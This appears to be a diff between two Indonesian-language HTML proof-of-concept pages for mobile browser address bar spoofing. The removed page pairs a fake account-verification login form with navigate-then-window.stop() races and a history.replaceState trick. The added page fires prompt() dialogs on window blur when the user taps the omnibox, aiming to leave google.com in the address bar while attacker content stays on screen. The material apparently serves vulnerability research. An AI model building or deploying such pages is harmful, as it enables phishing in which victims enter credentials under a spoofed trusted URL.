@@ -1,203 +1,122 @@
-<!doctype html>
-<html>
+<!DOCTYPE html>
+<html lang="id">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Stop Then Type Manual - Origin Probe</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PoC - Blur + Prompt Chain</title>
 <style>
-body {
-  margin: 0;
-  padding: 20px 16px;
-  font-family: Arial, sans-serif;
-  background: rgb(245, 247, 250);
-  color: rgb(32, 33, 36);
-}
-.card {
-  max-width: 420px;
-  margin: 0 auto 16px;
-  background: rgb(255, 255, 255);
-  border: 1px solid rgb(218, 220, 224);
-  border-radius: 10px;
-  padding: 16px;
-}
-.badge {
-  display: inline-block;
-  background: rgb(217, 48, 37);
-  color: rgb(255, 255, 255);
-  padding: 4px 10px;
-  border-radius: 999px;
-  font-size: 12px;
-  font-weight: 700;
-  letter-spacing: 0.4px;
-}
-h1 {
-  font-size: 20px;
-  margin: 10px 0 6px;
-}
-p {
-  font-size: 14px;
-  line-height: 1.5;
-  margin: 6px 0;
-}
-.probe {
-  background: rgb(23, 23, 23);
-  color: rgb(0, 255, 128);
-  font-family: monospace;
-  font-size: 13px;
-  border-radius: 8px;
-  padding: 12px;
-  margin-top: 10px;
-  white-space: pre-wrap;
-  word-break: break-all;
-}
-.btn {
-  display: block;
-  width: 100%;
-  padding: 13px;
-  margin-top: 10px;
-  border: none;
-  border-radius: 8px;
-  font-size: 15px;
-  font-weight: 700;
-  color: rgb(255, 255, 255);
-  background: rgb(26, 115, 232);
-  cursor: pointer;
-}
-.btn.danger { background: rgb(217, 48, 37); }
-.btn.gray { background: rgb(95, 99, 104); }
-.btn:active { opacity: 0.85; }
-input {
-  width: 100%;
-  padding: 12px;
-  margin-top: 8px;
-  border: 1px solid rgb(218, 220, 224);
-  border-radius: 8px;
-  font-size: 15px;
-  box-sizing: border-box;
-}
-.note {
-  background: rgb(254, 247, 224);
-  border-left: 4px solid rgb(249, 171, 0);
-  padding: 10px 12px;
-  font-size: 12px;
-  border-radius: 6px;
-  margin-top: 12px;
-}
-.form-title {
-  text-align: center;
-  font-size: 18px;
-  font-weight: 700;
-  margin-top: 6px;
-}
+  body { font-family: sans-serif; padding: 16px; background: #f5f5f5; }
+  .card { background: #fff; border-radius: 12px; padding: 16px; margin-bottom: 16px; box-shadow: 0 1px 4px rgba(0,0,0,.1); }
+  .log { background: #111; color: #0f0; font-family: monospace; font-size: 12px; padding: 12px; border-radius: 8px; white-space: pre-wrap; word-break: break-all; max-height: 220px; overflow: auto; }
+  button { width: 100%; padding: 12px; border: none; border-radius: 8px; background: #1a73e8; color: #fff; font-size: 15px; font-weight: 600; margin-top: 8px; }
+  .status { font-size: 13px; color: #555; margin-top: 8px; }
+  .warn { background: #fff8e1; border-left: 4px solid #f9a825; padding: 10px; border-radius: 4px; font-size: 13px; }
 </style>
 </head>
 <body>
 
 <div class="card">
-  <span class="badge">ATTACKER DOCUMENT</span>
-  <h1>Halaman Penyerang Aktif</h1>
-  <p>Jika address bar menampilkan <b>google.com</b> tetapi kotak hitam di bawah masih menampilkan origin ini, maka terjadi <b>address bar spoofing</b>.</p>
-
-  <div class="probe" id="probe">Memuat probe...</div>
-
-  <div class="note">Catat nilai <b>href</b> dan <b>domain</b> di atas. Jika masih milik origin ini sementara address bar UI menunjukkan google.com, simpan tangkapan layarnya.</div>
+  <h2>PoC Blur + Prompt Chain</h2>
+  <div class="warn">
+    <b>Cara tes:</b><br>
+    1. Salin URL Google (misal <code>https://www.google.com/goto?url=...</code>).<br>
+    2. Tap omnibox, paste URL (jangan Enter dulu).<br>
+    3. Begitu fokus pindah dari halaman ke omnibox, <code>blur</code> kepicu dan dialog <code>prompt()</code> muncul.<br>
+    4. Tutup dialog / keluar omnibox → cek apakah address bar nyangkut di Google sementara konten ini masih tampil.
+  </div>
+  <div class="status" id="status">Status: idle</div>
 </div>
 
 <div class="card">
-  <div class="form-title">Verifikasi Akun</div>
-  <p style="text-align:center;font-size:13px;color:rgb(95,99,104);">Masukkan kredensial untuk melanjutkan</p>
-  <input type="text" placeholder="Email atau nomor telepon" id="emailInput">
-  <input type="password" placeholder="Kata sandi" id="passInput">
-  <button class="btn" id="submitBtn">Masuk</button>
-</div>
-
-<div class="card">
-  <p><b>Langkah uji:</b></p>
-  <p>1. Tekan tombol <b>Mulai Navigasi ke google.com</b> lalu segera tekan <b>Stop</b> (tombol X di browser) sebelum halaman selesai dimuat.</p>
-  <p>2. Setelah berhenti, ketik manual <b>google.com</b> di address bar dan tekan Enter.</p>
-  <p>3. Amati: apakah address bar menampilkan google.com sementara halaman ini (ATTACKER DOCUMENT) masih tampil.</p>
-  <p>4. Coba juga pindah ke Home / tab lain lalu balik ke tab ini untuk melihat apakah state spoof bertahan.</p>
-
-  <button class="btn" id="navBtn">Mulai Navigasi ke google.com</button>
-  <button class="btn danger" id="stopBtn">Panggil window.stop()</button>
-  <button class="btn gray" id="stopDelayBtn">Navigasi + stop setelah 150 ms</button>
-  <button class="btn gray" id="stopMicroBtn">Navigasi + stop via microtask</button>
-  <button class="btn gray" id="spoofAddrBtn">Coba history.replaceState(/google.com)</button>
+  <div class="log" id="log">[log] menunggu event...</div>
+  <button id="resetBtn">Reset Trigger</button>
 </div>
 
 <script>
-var probe = document.getElementById("probe");
+(function () {
+  const logEl = document.getElementById('log');
+  const statusEl = document.getElementById('status');
 
-function updateProbe() {
-  var href = "n/a";
-  var domain = "n/a";
-  var referrer = "n/a";
-  try { href = location.href; } catch (e) {}
-  try { domain = document.domain; } catch (e) {}
-  try { referrer = document.referrer || "empty"; } catch (e) {}
-  probe.textContent =
-    "href     : " + href + "\n" +
-    "domain   : " + domain + "\n" +
-    "referrer : " + referrer + "\n" +
-    "time     : " + new Date().toLocaleTimeString();
-}
+  let triggered = false;
+  let blurCount = 0;
+  let promptMode = 'single'; // 'single' | 'loop'
+  let delayMs = 150;
 
-updateProbe();
-setInterval(updateProbe, 1000);
-
-document.addEventListener("visibilitychange", function () {
-  updateProbe();
-});
-
-window.addEventListener("pageshow", function () {
-  updateProbe();
-});
-
-document.getElementById("navBtn").addEventListener("click", function () {
-  location.href = "https://google.com";
-});
-
-document.getElementById("stopBtn").addEventListener("click", function () {
-  try { window.stop(); } catch (e) {}
-  updateProbe();
-});
-
-document.getElementById("stopDelayBtn").addEventListener("click", function () {
-  location.href = "https://google.com";
-  setTimeout(function () {
-    try { window.stop(); } catch (e) {}
-    updateProbe();
-  }, 150);
-});
-
-document.getElementById("stopMicroBtn").addEventListener("click", function () {
-  location.href = "https://google.com";
-  queueMicrotask(function () {
-    try { window.stop(); } catch (e) {}
-    updateProbe();
-  });
-});
-
-document.getElementById("spoofAddrBtn").addEventListener("click", function () {
-  try {
-    history.replaceState(null, "", "/google.com");
-    updateProbe();
-  } catch (e) {
-    alert("replaceState gagal: " + e.message);
+  function log(msg) {
+    const t = new Date().toLocaleTimeString();
+    logEl.textContent += `\n[${t}] ${msg}`;
+    logEl.scrollTop = logEl.scrollHeight;
   }
-});
 
-document.getElementById("submitBtn").addEventListener("click", function () {
-  var email = document.getElementById("emailInput").value;
-  var pass = document.getElementById("passInput").value;
-  alert(
-    "Data akan dikirim ke origin attacker.\n" +
-    "href saat ini: " + location.href + "\n" +
-    "domain: " + document.domain + "\n" +
-    "email: " + email + "\n" +
-    "pass length: " + pass.length
-  );
-});
+  function setStatus(s) {
+    statusEl.textContent = 'Status: ' + s;
+  }
+
+  function firePrompt() {
+    if (triggered) return;
+    triggered = true;
+    setStatus('triggered');
+    log('Trigger aktif, delay=' + delayMs + 'ms, mode=' + promptMode);
+
+    setTimeout(() => {
+      try {
+        log('Memanggil prompt()...');
+        if (promptMode === 'loop') {
+          // Loop terbatas; hindari while(true) yang bisa freeze total
+          for (let i = 0; i < 3; i++) {
+            prompt('Verifikasi diperlukan (' + (i + 1) + '/3)');
+          }
+        } else {
+          prompt('Verifikasi diperlukan untuk melanjutkan');
+        }
+        log('prompt() selesai / ditutup.');
+        log('Cek omnibox sekarang: apakah masih google.com?');
+      } catch (e) {
+        log('Error prompt: ' + e.message);
+      }
+    }, delayMs);
+  }
+
+  // Event utama: blur saat user fokus ke omnibox / keluar window
+  window.addEventListener('blur', () => {
+    blurCount++;
+    log('window blur #' + blurCount);
+    firePrompt();
+  });
+
+  // Fallback: visibilitychange (switch app / background)
+  document.addEventListener('visibilitychange', () => {
+    if (document.hidden) {
+      log('visibilitychange: hidden');
+      firePrompt();
+    }
+  });
+
+  // Fallback: pagehide / beforeunload
+  window.addEventListener('pagehide', () => {
+    log('pagehide');
+  });
+
+  window.addEventListener('beforeunload', (e) => {
+    log('beforeunload');
+    // Di mobile sering di-skip, tapi dicatat buat debug
+  });
+
+  // Reset tombol
+  document.getElementById('resetBtn').addEventListener('click', () => {
+    triggered = false;
+    blurCount = 0;
+    setStatus('idle (reset)');
+    log('--- RESET ---');
+  });
+
+  // Debug info awal
+  log('Origin: ' + location.origin);
+  log('Href: ' + location.href);
+  log('Referrer: ' + (document.referrer || 'empty'));
+  log('Siap. Tap omnibox buat trigger blur.');
+})();
 </script>
+
 </body>
 </html>
